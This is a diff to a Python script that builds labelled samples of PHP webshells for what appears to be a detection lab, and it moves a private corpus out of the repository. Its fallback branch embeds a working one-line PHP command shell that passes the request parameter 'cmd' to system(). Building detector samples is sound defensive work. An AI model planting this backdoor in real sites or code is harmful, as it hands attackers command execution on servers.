@@ -12,22 +12,26 @@ Assemble the ready-made, self-contained sample set for the Defense Lab.
     bearing) but carry no operational detector-evasion content. Per the talk's
     disclosure stance, operational harvested traces are NOT shipped.
 
-Run:  python3 build_samples.py
+Run:  python3 scripts/build_samples.py
 """
 import json
 import base64
 import pathlib
 
-BASE = pathlib.Path(__file__).resolve().parent
-SAMPLES_DIR = BASE / "data" / "samples"
-TRACES_DIR = BASE / "data" / "traces"
+import sys
+
+BASE = pathlib.Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(BASE))
+from core.paths import SAMPLES_DIR, TRACES_DIR_SHIPPED as TRACES_DIR, CORPUS_DIR   # noqa: E402
+
 SAMPLES_DIR.mkdir(parents=True, exist_ok=True)
 TRACES_DIR.mkdir(parents=True, exist_ok=True)
 
-CORPUS_CANDIDATES = [
-    pathlib.Path("/home/ailab/hangnt214/2026_prompt_inj/dataset/php-webshells/Collection_clean"),
-    BASE.parent / "dataset" / "php-webshells" / "Collection_clean",
-]
+# The public-webshell corpus is withheld material (never committed): $HANG_CORPUS_DIR,
+# default data/private/corpus/php-webshells — see core/paths.py. Without it the already-
+# shipped malicious samples are kept as they are (only a fresh checkout with no samples
+# gets a single minimal public demo webshell).
+CORPUS_CANDIDATES = [CORPUS_DIR]
 
 WEBSHELLS = [
     ("cmd", "cmd.php", "Minimal $_REQUEST['cmd'] -> system() backdoor"),
@@ -368,6 +372,11 @@ def main():
             }, ensure_ascii=False, indent=2))
             n += 1
         print(f"[malicious] wrote {n} public webshell artifacts from {corpus}")
+    elif (SAMPLES_DIR / "cmd.json").is_file():
+        n = len([f for f in SAMPLES_DIR.glob("*.json")
+                 if '"label": "malicious"' in f.read_text()])
+        print(f"[malicious] corpus not found ({CORPUS_CANDIDATES[0]}) — keeping the "
+              f"{n} shipped malicious samples untouched")
     else:
         code = ("<?php\n// public, widely-known minimal command shell\n"
                 "if (isset($_REQUEST['cmd'])) { echo '<pre>'; system($_REQUEST['cmd']); echo '</pre>'; }\n")
